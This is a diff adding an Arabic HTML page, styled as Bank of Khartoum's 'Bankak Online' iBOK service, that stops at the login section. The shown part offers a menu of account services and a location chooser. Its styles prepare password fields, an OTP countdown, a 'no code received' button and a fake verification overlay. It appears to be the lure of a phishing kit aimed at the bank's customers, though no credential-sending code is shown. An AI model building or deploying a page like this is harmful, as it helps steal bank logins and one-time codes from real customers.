@@ -1,0 +1,1314 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>خدمات بنكك أونلاين - بنك الخرطوم</title>
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800&family=Cairo:wght@400;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --primary-red: #d92323;
+            --dark-red: #a81414;
+            --accent-gold: #f5b82e;
+            --bg-light: #f4f5f8;
+            --card-bg: #ffffff;
+            --text-dark: #222222;
+            --text-muted: #6e737b;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Tajawal', 'Cairo', sans-serif;
+        }
+
+        html { -webkit-text-size-adjust: 100%; }
+
+        body {
+            background-color: var(--bg-light);
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            min-height: 100vh;
+            padding: 0;
+            color: var(--text-dark);
+            font-size: 15px;
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        .app-container {
+            width: 100%;
+            max-width: 440px;
+            background-color: var(--bg-light);
+            min-height: 100vh;
+            position: relative;
+            box-shadow: 0 10px 35px rgba(0, 0, 0, 0.08);
+            overflow-x: hidden;
+        }
+
+        .ibok-banner {
+            background: linear-gradient(135deg, #e52828 0%, #c61616 100%);
+            color: #ffffff;
+            padding: 14px 16px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 12px;
+            box-shadow: 0 4px 14px rgba(198, 22, 22, 0.25);
+            position: relative;
+        }
+
+        .ibok-brand {
+            display: flex;
+            flex-direction: column;
+            align-items: flex-start;
+            line-height: 1.05;
+            flex-shrink: 0;
+        }
+
+        .ibok-logo-row {
+            display: flex;
+            align-items: center;
+            gap: 2px;
+            font-size: 24px;
+            font-weight: 800;
+            letter-spacing: 0.5px;
+            color: #ffffff;
+        }
+
+        .ibok-signal {
+            display: inline-block;
+            color: var(--accent-gold);
+            transform: translateY(-6px);
+        }
+
+        .ibok-ar-sub {
+            font-size: 15px;
+            font-weight: 700;
+            color: #ffffff;
+            margin-top: 2px;
+        }
+
+        .ibok-divider {
+            width: 1.5px;
+            height: 40px;
+            background-color: rgba(255, 255, 255, 0.55);
+            flex-shrink: 0;
+        }
+
+        .ibok-services-text {
+            display: flex;
+            flex-direction: column;
+            text-align: right;
+            flex-grow: 1;
+        }
+
+        .ibok-ar-title {
+            font-size: 13.5px;
+            font-weight: 700;
+            color: #ffffff;
+            line-height: 1.3;
+        }
+
+        .ibok-en-title {
+            font-size: 12px;
+            font-weight: 700;
+            color: var(--accent-gold);
+            direction: ltr;
+            text-align: right;
+            line-height: 1.25;
+            margin-top: 2px;
+        }
+
+        .screen {
+            display: none;
+            padding: 20px 15px 40px;
+        }
+
+        .screen.active {
+            display: block;
+            animation: fadeSlideIn 0.32s cubic-bezier(0.22, 1, 0.36, 1);
+        }
+
+        @keyframes fadeSlideIn {
+            from { opacity: 0; transform: translateY(12px); }
+            to   { opacity: 1; transform: translateY(0); }
+        }
+
+        .header-title {
+            text-align: center;
+            margin: 18px 0 22px;
+        }
+
+        .header-title h1 {
+            color: var(--dark-red);
+            font-size: 23px;
+            font-weight: 800;
+            line-height: 1.45;
+            margin-bottom: 8px;
+        }
+
+        .header-title p {
+            color: var(--text-muted);
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .service-card {
+            background-color: var(--card-bg);
+            border: 1px solid rgba(0, 0, 0, 0.04);
+            border-radius: 16px;
+            padding: 16px 18px;
+            margin-bottom: 13px;
+            display: flex;
+            align-items: center;
+            justify-content: flex-start;
+            box-shadow: 0 4px 14px rgba(0, 0, 0, 0.05);
+            cursor: pointer;
+            transition: transform 0.22s ease, box-shadow 0.22s ease, border-color 0.22s ease;
+        }
+
+        .service-card:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 24px rgba(183, 28, 28, 0.12);
+            border-color: rgba(217, 35, 35, 0.22);
+        }
+
+        .service-card:active { transform: scale(0.98); }
+
+        .service-icon {
+            width: 62px;
+            height: 62px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+            margin-left: 16px;
+            transition: transform 0.25s ease;
+        }
+
+        .service-card:hover .service-icon { transform: scale(1.07); }
+
+        .service-info {
+            text-align: right;
+            flex-grow: 1;
+        }
+
+        .service-title {
+            color: var(--dark-red);
+            font-size: 16.5px;
+            font-weight: 700;
+            margin-bottom: 4px;
+            line-height: 1.4;
+        }
+
+        .service-desc {
+            color: var(--text-muted);
+            font-size: 13px;
+            line-height: 1.5;
+            font-weight: 500;
+        }
+
+        .icon-badge {
+            width: 54px;
+            height: 54px;
+            border-radius: 16px;
+            background: linear-gradient(145deg, #ff5555 0%, #e02424 42%, #a81414 100%);
+            box-shadow:
+                0 6px 16px rgba(168, 20, 20, 0.34),
+                0 2px 4px rgba(168, 20, 20, 0.22),
+                inset 0 1px 0 rgba(255, 255, 255, 0.32),
+                inset 0 -2px 6px rgba(0, 0, 0, 0.2);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .icon-badge::after {
+            content: "";
+            position: absolute;
+            top: 3px;
+            left: 7px;
+            right: 7px;
+            height: 46%;
+            border-radius: 50%;
+            background: linear-gradient(180deg, rgba(255, 255, 255, 0.34), rgba(255, 255, 255, 0));
+            pointer-events: none;
+        }
+
+        .icon-badge svg {
+            position: relative;
+            z-index: 1;
+            filter: drop-shadow(0 1px 1px rgba(0, 0, 0, 0.22));
+        }
+
+        .icon-badge.round { border-radius: 50%; }
+
+        .icon-badge.soft {
+            background: linear-gradient(145deg, #ffffff 0%, #fff3f3 55%, #fde3e3 100%);
+            border: 1px solid rgba(217, 35, 35, 0.18);
+            box-shadow:
+                0 5px 14px rgba(168, 20, 20, 0.14),
+                inset 0 1px 0 rgba(255, 255, 255, 0.9),
+                inset 0 -2px 5px rgba(168, 20, 20, 0.06);
+        }
+
+        .icon-badge.soft::after {
+            background: linear-gradient(180deg, rgba(255, 255, 255, 0.7), rgba(255, 255, 255, 0));
+        }
+
+        .icon-badge.soft svg {
+            filter: drop-shadow(0 1px 1px rgba(168, 20, 20, 0.18));
+        }
+
+        .location-header {
+            text-align: center;
+            margin: 14px 0 24px;
+        }
+
+        .location-header h2 {
+            color: var(--text-dark);
+            font-size: 23px;
+            font-weight: 800;
+            margin-bottom: 8px;
+        }
+
+        .location-header p {
+            color: var(--text-muted);
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .location-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 14px;
+        }
+
+        .location-card {
+            background-color: var(--card-bg);
+            border: 1.5px solid rgba(0, 0, 0, 0.05);
+            border-radius: 16px;
+            padding: 24px 12px;
+            text-align: center;
+            box-shadow: 0 4px 16px rgba(0, 0, 0, 0.04);
+            cursor: pointer;
+            transition: transform 0.22s ease, box-shadow 0.22s ease, border-color 0.22s ease;
+        }
+
+        .location-card:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 22px rgba(183, 28, 28, 0.12);
+            border-color: rgba(217, 35, 35, 0.35);
+        }
+
+        .location-card:active { transform: scale(0.97); }
+
+        .location-pin {
+            width: 62px;
+            height: 76px;
+            margin: 0 auto 14px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            filter: drop-shadow(0 4px 8px rgba(168, 20, 20, 0.18));
+        }
+
+        .location-title {
+            color: var(--text-dark);
+            font-size: 17px;
+            font-weight: 800;
+            margin-bottom: 5px;
+        }
+
+        .location-sub {
+            color: var(--text-muted);
+            font-size: 12.5px;
+            font-weight: 500;
+            line-height: 1.45;
+        }
+
+        .details-box, .form-card {
+            background-color: var(--card-bg);
+            border-radius: 16px;
+            padding: 24px 20px;
+            box-shadow: 0 6px 22px rgba(0, 0, 0, 0.05);
+            text-align: center;
+            border: 1px solid rgba(0, 0, 0, 0.04);
+        }
+
+        .details-icon {
+            width: 78px;
+            height: 78px;
+            background: linear-gradient(145deg, #ff5555 0%, #e02424 42%, #a81414 100%);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 16px auto;
+            position: relative;
+            overflow: hidden;
+            box-shadow:
+                0 10px 22px rgba(168, 20, 20, 0.34),
+                0 3px 6px rgba(168, 20, 20, 0.22),
+                inset 0 2px 0 rgba(255, 255, 255, 0.34),
+                inset 0 -4px 10px rgba(0, 0, 0, 0.22);
+        }
+
+        .details-icon::after {
+            content: "";
+            position: absolute;
+            top: 5px;
+            left: 12px;
+            right: 12px;
+            height: 44%;
+            border-radius: 50%;
+            background: linear-gradient(180deg, rgba(255, 255, 255, 0.36), rgba(255, 255, 255, 0));
+            pointer-events: none;
+        }
+
+        .details-icon svg {
+            position: relative;
+            z-index: 1;
+            filter: drop-shadow(0 2px 2px rgba(0, 0, 0, 0.24));
+        }
+
+        .details-title, .form-title {
+            color: var(--dark-red);
+            font-size: 21px;
+            font-weight: 800;
+            margin-bottom: 7px;
+            line-height: 1.45;
+        }
+
+        .details-subtitle, .form-subtitle {
+            color: var(--text-muted);
+            font-size: 14px;
+            margin-bottom: 22px;
+            line-height: 1.65;
+            font-weight: 500;
+        }
+
+        .steps-container {
+            text-align: right;
+            margin-bottom: 24px;
+            background: #fafafa;
+            padding: 16px;
+            border-radius: 12px;
+            border: 1px solid #efefef;
+        }
+
+        .steps-header {
+            color: var(--dark-red);
+            font-size: 16px;
+            font-weight: 700;
+            margin-bottom: 14px;
+            text-align: center;
+        }
+
+        .step-item {
+            display: flex;
+            align-items: center;
+            margin-bottom: 12px;
+            color: #3d4147;
+            font-size: 14.5px;
+            font-weight: 500;
+            line-height: 1.6;
+        }
+
+        .step-item:last-child { margin-bottom: 0; }
+
+        .step-number {
+            background-color: #fde8e8;
+            color: var(--dark-red);
+            font-weight: 700;
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 12px;
+            margin-left: 10px;
+            flex-shrink: 0;
+        }
+
+        .input-group {
+            text-align: right;
+            margin-bottom: 18px;
+            position: relative;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 14.5px;
+            font-weight: 700;
+            color: #333;
+            margin-bottom: 8px;
+        }
+
+        .input-field, .select-field {
+            width: 100%;
+            padding: 13px 15px;
+            border: 1.5px solid #e2e5ea;
+            background-color: #f9fafc;
+            border-radius: 10px;
+            font-size: 15.5px;
+            font-weight: 500;
+            line-height: 1.6;
+            color: var(--text-dark);
+            outline: none;
+            transition: border-color 0.2s, background-color 0.2s, box-shadow 0.2s;
+        }
+
+        .input-field::placeholder {
+            color: #9aa0a8;
+            font-weight: 400;
+        }
+
+        .input-field:focus, .select-field:focus {
+            border-color: var(--primary-red);
+            background-color: #ffffff;
+            box-shadow: 0 0 0 3px rgba(217, 35, 35, 0.1);
+        }
+
+        .select-field {
+            appearance: none;
+            -webkit-appearance: none;
+            background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg xmlns='http://www.w3.org/2000/svg' width='16' height='16' viewBox='0 0 24 24' fill='none' stroke='%238a8f98' stroke-width='2.4' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpolyline points='6 9 12 15 18 9'/%3E%3C/svg%3E");
+            background-repeat: no-repeat;
+            background-position: left 14px center;
+            background-size: 16px;
+            padding-left: 40px;
+            cursor: pointer;
+        }
+
+        .input-field.invalid {
+            border-color: #d92323;
+            background-color: #fff5f5;
+        }
+
+        .password-wrap { position: relative; }
+
+        .password-wrap .input-field { padding-left: 48px; }
+
+        .toggle-password {
+            position: absolute;
+            left: 6px;
+            top: 50%;
+            transform: translateY(-50%);
+            width: 36px;
+            height: 36px;
+            border: none;
+            background: transparent;
+            border-radius: 8px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #8a8f98;
+            transition: color 0.2s ease, background 0.2s ease, transform 0.15s ease;
+            padding: 0;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .toggle-password:hover {
+            color: #d92323;
+            background: rgba(217, 35, 35, 0.08);
+        }
+
+        .toggle-password:active { transform: translateY(-50%) scale(0.94); }
+
+        .toggle-password:focus-visible {
+            outline: 2px solid rgba(217, 35, 35, 0.45);
+            outline-offset: 1px;
+        }
+
+        .toggle-password svg {
+            width: 20px;
+            height: 20px;
+            stroke: currentColor;
+            stroke-width: 1.8;
+            fill: none;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+            pointer-events: none;
+        }
+
+        .toggle-password .eye-closed { display: none; }
+        .toggle-password.showing .eye-open { display: none; }
+        .toggle-password.showing .eye-closed { display: block; }
+
+        .forgot-link {
+            display: inline-block;
+            text-align: right;
+            color: var(--dark-red);
+            font-size: 13px;
+            font-weight: 600;
+            margin-top: -6px;
+            margin-bottom: 18px;
+            text-decoration: none;
+            width: 100%;
+        }
+
+        .btn-submit {
+            width: 100%;
+            background: linear-gradient(135deg, #d92323 0%, #a81414 100%);
+            color: #ffffff;
+            border: none;
+            padding: 13px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            box-shadow: 0 4px 14px rgba(168, 20, 20, 0.25);
+            transition: transform 0.18s ease, box-shadow 0.2s ease, opacity 0.2s ease;
+            font-family: 'Tajawal', 'Cairo', sans-serif;
+        }
+
+        .btn-submit:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 6px 18px rgba(168, 20, 20, 0.32);
+        }
+
+        .btn-submit:active { transform: scale(0.98); }
+
+        .btn-submit:disabled {
+            opacity: 0.55;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: 0 2px 8px rgba(168, 20, 20, 0.15);
+        }
+
+        .btn-row {
+            display: flex;
+            gap: 10px;
+            margin-top: 4px;
+        }
+
+        .btn-row .btn-submit {
+            flex: 1;
+            width: auto;
+        }
+
+        .btn-secondary {
+            flex: 1;
+            background: linear-gradient(135deg, #d92323 0%, #a81414 100%);
+            color: #ffffff;
+            border: none;
+            padding: 13px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            box-shadow: 0 4px 14px rgba(168, 20, 20, 0.25);
+            transition: transform 0.18s ease, box-shadow 0.2s ease, opacity 0.2s ease;
+            font-family: 'Tajawal', 'Cairo', sans-serif;
+        }
+
+        .btn-secondary:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 6px 18px rgba(168, 20, 20, 0.32);
+        }
+
+        .btn-secondary:active { transform: scale(0.98); }
+
+        .btn-no-otp {
+            display: none;
+            background: transparent;
+            border: none;
+            padding: 4px 2px;
+            margin: 6px auto 12px auto;
+            color: var(--dark-red);
+            font-size: 13.5px;
+            font-weight: 700;
+            text-decoration: underline;
+            cursor: pointer;
+            width: auto;
+            box-shadow: none;
+            border-radius: 0;
+            font-family: 'Tajawal', 'Cairo', sans-serif;
+        }
+
+        .btn-no-otp:hover { color: var(--primary-red); }
+
+        .timer-text {
+            color: var(--dark-red);
+            font-size: 13.5px;
+            font-weight: 700;
+            margin-top: 14px;
+            margin-bottom: 4px;
+        }
+
+        .inline-notice {
+            display: none;
+            background-color: #fff5f5;
+            border: 1px solid #fad2d2;
+            color: var(--dark-red);
+            font-size: 13.5px;
+            font-weight: 700;
+            padding: 11px 14px;
+            border-radius: 10px;
+            margin-bottom: 14px;
+            text-align: right;
+            line-height: 1.6;
+        }
+
+        .verify-overlay {
+            position: fixed;
+            inset: 0;
+            z-index: 2000;
+            display: none;
+            align-items: center;
+            justify-content: center;
+            background: rgba(244, 245, 248, 0.55);
+            backdrop-filter: blur(9px);
+            -webkit-backdrop-filter: blur(9px);
+        }
+
+        .verify-overlay.show { display: flex; }
+
+        .verify-box {
+            background: rgba(255, 255, 255, 0.96);
+            border-radius: 20px;
+            padding: 28px 40px;
+            text-align: center;
+            box-shadow:
+                0 18px 48px rgba(168, 20, 20, 0.2),
+                0 2px 6px rgba(168, 20, 20, 0.12),
+                inset 0 1px 0 rgba(255, 255, 255, 0.9);
+            border: 1px solid rgba(217, 35, 35, 0.14);
+            animation: verifyPop 0.28s cubic-bezier(0.22, 1, 0.36, 1);
+        }
+
+        @keyframes verifyPop {
+            from { opacity: 0; transform: scale(0.94) translateY(6px); }
+            to   { opacity: 1; transform: scale(1) translateY(0); }
+        }
+
+        .verify-spinner {
+            width: 46px;
+            height: 46px;
+            border: 4px solid #fde8e8;
+            border-top: 4px solid #d92323;
+            border-radius: 50%;
+            margin: 0 auto 14px auto;
+            animation: spinLoader 0.9s linear infinite;
+        }
+
+        @keyframes spinLoader {
+            0%   { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .verify-text {
+            color: #a81414;
+            font-weight: 800;
+            font-size: 16px;
+            letter-spacing: 0.2px;
+            margin-bottom: 8px;
+        }
+
+        .verify-dots {
+            display: inline-flex;
+            gap: 4px;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .verify-dots span {
+            display: inline-block;
+            font-size: 26px;
+            line-height: 1;
+            color: #d92323;
+            font-weight: 900;
+            animation: dotPulse 1.2s infinite ease-in-out;
+        }
+
+        .verify-dots span:nth-child(2) { animation-delay: 0.2s; }
+        .verify-dots span:nth-child(3) { animation-delay: 0.4s; }
+
+        @keyframes dotPulse {
+            0%, 100% { opacity: 0.2; transform: translateY(0); }
+            50%      { opacity: 1;   transform: translateY(-4px); }
+        }
+
+        .error-box {
+            background: rgba(255, 255, 255, 0.97);
+            border-radius: 20px;
+            padding: 30px 44px;
+            text-align: center;
+            border: 1.5px solid rgba(217, 35, 35, 0.32);
+            box-shadow:
+                0 18px 48px rgba(168, 20, 20, 0.26),
+                0 2px 6px rgba(168, 20, 20, 0.16),
+                inset 0 1px 0 rgba(255, 255, 255, 0.9);
+            animation: verifyPop 0.28s cubic-bezier(0.22, 1, 0.36, 1);
+        }
+
+        .error-text {
+            color: #d92323;
+            font-weight: 800;
+            font-size: 19px;
+            letter-spacing: 0.3px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="app-container">
+
+    <header class="ibok-banner">
+        <div class="ibok-brand">
+            <div class="ibok-logo-row">
+                <svg class="ibok-signal" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round">
+                    <path d="M5 12.55a11 11 0 0 1 14.08 0"></path>
+                    <path d="M8.53 16.11a6 6 0 0 1 6.95 0"></path>
+                </svg>
+                <span>iBOK</span>
+            </div>
+            <div class="ibok-ar-sub">اي بوك</div>
+        </div>
+
+        <div class="ibok-divider"></div>
+
+        <div class="ibok-services-text">
+            <div class="ibok-ar-title">الخدمات المصرفية عبر الإنترنت</div>
+            <div class="ibok-en-title">Internet Banking Services</div>
+        </div>
+    </header>
+
+    <!-- ============ HOME ============ -->
+    <div id="screen-home" class="screen active">
+        <div class="header-title">
+            <h1>مرحباً بكم في خدمات بنكك<br>أونلاين</h1>
+            <p>الرجاء الاختيار من الخدمات المقدمة أدناه</p>
+        </div>
+
+        <div class="service-card" onclick="openDetails('تحديث بيانات', 'تحديث بيانات الحساب البنكي والمعلومات الشخصية.')">
+            <div class="service-icon">
+                <div class="icon-badge round">
+                    <svg width="27" height="27" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+                        <circle cx="12" cy="7" r="4"></circle>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">تحديث بيانات</h2>
+                <p class="service-desc">تحديث بيانات الحساب البنكي والمعلومات الشخصية.</p>
+            </div>
+        </div>
+
+        <div class="service-card" onclick="openDetails('تغيير رقم الهاتف', 'تحديث وتغيير رقم الهاتف المرتبط بالحساب البنكي.')">
+            <div class="service-icon">
+                <div class="icon-badge round">
+                    <svg width="27" height="27" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">تغيير رقم الهاتف</h2>
+                <p class="service-desc">تحديث وتغيير رقم الهاتف المرتبط بالحساب.</p>
+            </div>
+        </div>
+
+        <div class="service-card" onclick="openDetails('تنشيط حساب Access Block', 'تنشيط وتفعيل حساب Access Block وإدارة صلاحيات الوصول.')">
+            <div class="service-icon">
+                <div class="icon-badge round">
+                    <svg width="27" height="27" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"></path>
+                        <circle cx="9" cy="7" r="4"></circle>
+                        <path d="M23 21v-2a4 4 0 0 0-3-3.87"></path>
+                        <path d="M16 3.13a4 4 0 0 1 0 7.75"></path>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">تنشيط حساب Access Block</h2>
+                <p class="service-desc">تنشيط وتفعيل حساب Access Block وإدارة الوصول.</p>
+            </div>
+        </div>
+
+        <div class="service-card" onclick="openDetails('التحويلات الخاطئة', 'معالجة أخطاء التحويلات البنكية.')">
+            <div class="service-icon">
+                <div class="icon-badge soft">
+                    <svg width="30" height="30" viewBox="0 0 24 24" fill="none" stroke="#d92323" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M6.5 7.5H19M19 7.5L15.5 4M19 7.5L15.5 11"/>
+                        <path d="M17.5 16.5H5M5 16.5L8.5 13M5 16.5L8.5 20"/>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">التحويلات الخاطئة</h2>
+                <p class="service-desc">معالجة أخطاء التحويلات البنكية.</p>
+            </div>
+        </div>
+
+        <div class="service-card" onclick="openDetails('خدمات العملات الأجنبية', 'تفعيل وإدارة العملات الأجنبية.')">
+            <div class="service-icon">
+                <div class="icon-badge round">
+                    <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <circle cx="12" cy="12" r="10"></circle>
+                        <line x1="2" y1="12" x2="22" y2="12"></line>
+                        <path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"></path>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">خدمات العملات الأجنبية</h2>
+                <p class="service-desc">تفعيل وإدارة العملات الأجنبية.</p>
+            </div>
+        </div>
+
+        <div class="service-card" onclick="openDetails('رفع سقف التحويلات اليومية', 'زيادة الحد اليومي للتحويلات.')">
+            <div class="service-icon">
+                <div class="icon-badge round">
+                    <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <polyline points="23 6 13.5 15.5 8.5 10.5 1 18"></polyline>
+                        <polyline points="17 6 23 6 23 12"></polyline>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">رفع سقف التحويلات اليومية</h2>
+                <p class="service-desc">زيادة الحد اليومي للتحويلات.</p>
+            </div>
+        </div>
+
+        <div class="service-card" onclick="openDetails('كشف الحساب', 'الحصول على كشف حساب مفصل.')">
+            <div class="service-icon">
+                <div class="icon-badge">
+                    <svg width="27" height="27" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"></path>
+                        <polyline points="14 2 14 8 20 8"></polyline>
+                        <line x1="8" y1="13" x2="16" y2="13"></line>
+                        <line x1="8" y1="17" x2="13" y2="17"></line>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">كشف الحساب</h2>
+                <p class="service-desc">الحصول على كشف حساب مفصل.</p>
+            </div>
+        </div>
+
+        <div class="service-card" onclick="openDetails('بطاقة فيزا افتراضية', 'تفعيل بطاقة فيزا للاستخدام الإلكتروني.')">
+            <div class="service-icon">
+                <div class="icon-badge">
+                    <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <rect x="1" y="4" width="22" height="16" rx="2" ry="2"></rect>
+                        <line x1="1" y1="10" x2="23" y2="10"></line>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">بطاقة فيزا افتراضية</h2>
+                <p class="service-desc">تفعيل بطاقة فيزا للاستخدام الإلكتروني.</p>
+            </div>
+        </div>
+
+        <div class="service-card" onclick="openDetails('حساب جاري و حساب مميز', 'فتح أو ترقية الحساب.')">
+            <div class="service-icon">
+                <div class="icon-badge">
+                    <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <rect x="2" y="5" width="20" height="14" rx="2"></rect>
+                        <line x1="2" y1="10" x2="22" y2="10"></line>
+                        <circle cx="7" cy="15" r="1.2" fill="#ffffff"></circle>
+                    </svg>
+                </div>
+            </div>
+            <div class="service-info">
+                <h2 class="service-title">حساب جاري و حساب مميز</h2>
+                <p class="service-desc">فتح أو ترقية الحساب.</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- ============ DETAILS ============ -->
+    <div id="screen-details" class="screen">
+        <div class="details-box">
+            <div class="details-icon">
+                <svg width="38" height="38" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+                    <polyline points="20 6 9 17 4 12"></polyline>
+                </svg>
+            </div>
+            <h2 id="selected-service-title" class="details-title">رفع سقف التحويلات اليومية</h2>
+            <p id="selected-service-desc" class="details-subtitle">زيادة الحد اليومي للتحويلات البنكية.</p>
+
+            <div class="steps-container">
+                <h3 class="steps-header">خطوات تفعيل الخدمة</h3>
+                <div class="step-item"><span class="step-number">1</span> تسجيل الدخول للخدمات.</div>
+                <div class="step-item"><span class="step-number">2</span> اختر خدمة التحديث أو التنشيط.</div>
+                <div class="step-item"><span class="step-number">3</span> أدخل البيانات بدقة.</div>
+                <div class="step-item"><span class="step-number">4</span> تأكيد الهوية عبر رمز التحقق.</div>
+                <div class="step-item"><span class="step-number">5</span> إرسال الطلب للمراجعة.</div>
+            </div>
+
+            <button class="btn-submit" onclick="goToScreen('screen-location')">الانتقال إلى تسجيل الدخول</button>
+        </div>
+    </div>
+
+    <!-- ============ LOCATION ============ -->
+    <div id="screen-location" class="screen">
+        <div class="location-header">
+            <h2>أين تتواجد حالياً؟</h2>
+            <p>اختر موقعك للمتابعة إلى خدمات بنك الخرطوم</p>
+        </div>
+
+        <div class="location-grid">
+            <div class="location-card" onclick="selectLocation('خارج السودان')">
+                <div class="location-pin">
+                    <svg width="58" height="72" viewBox="0 0 64 78" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M32 2C16.536 2 4 14.536 4 30C4 50.5 32 76 32 76C32 76 60 50.5 60 30C60 14.536 47.464 2 32 2Z" fill="#f5b82e"/>
+                        <circle cx="32" cy="30" r="18" fill="#ffffff"/>
+                        <circle cx="32" cy="30" r="15" fill="#4aa3df"/>
+                        <path d="M25 20C27 21 29 21 31 23C30 25 27 26 26 28C24 27 22 25 22 22C23 21 24 20 25 20Z" fill="#77b85c"/>
+                        <path d="M33 25C36 25 39 27 40 30C38 33 36 37 34 40C32 38 31 35 30 32C29 29 31 26 33 25Z" fill="#77b85c"/>
+                        <path d="M21 31C23 31 24 33 23 35C21 35 19 34 19 32C20 31 20 31 21 31Z" fill="#77b85c"/>
+                    </svg>
+                </div>
+                <div class="location-title">خارج السودان</div>
+                <div class="location-sub">المتابعة من خارج السودان</div>
+            </div>
+
+            <div class="location-card" onclick="selectLocation('داخل السودان')">
+                <div class="location-pin">
+                    <svg width="58" height="72" viewBox="0 0 64 78" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M32 2C16.536 2 4 14.536 4 30C4 50.5 32 76 32 76C32 76 60 50.5 60 30C60 14.536 47.464 2 32 2Z" fill="#f5b82e"/>
+                        <circle cx="32" cy="30" r="18" fill="#ffffff"/>
+                        <defs>
+                            <clipPath id="sudanFlagClip">
+                                <circle cx="32" cy="30" r="15"/>
+                            </clipPath>
+                        </defs>
+                        <g clip-path="url(#sudanFlagClip)">
+                            <rect x="17" y="15" width="30" height="5" fill="#d92323"/>
+                            <rect x="17" y="20" width="30" height="5" fill="#ffffff"/>
+                            <rect x="17" y="25" width="30" height="5" fill="#1e1e1e"/>
+                            <rect x="17" y="30" width="30" height="15" fill="#ffffff"/>
+                            <polygon points="17,15 31,30 17,45" fill="#1e8e3e"/>
+                        </g>
+                    </svg>
+                </div>
+                <div class="location-title">داخل السودان</div>
+                <div class="location-sub">المتابعة من داخل السودان</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ============ LOGIN ============ -->
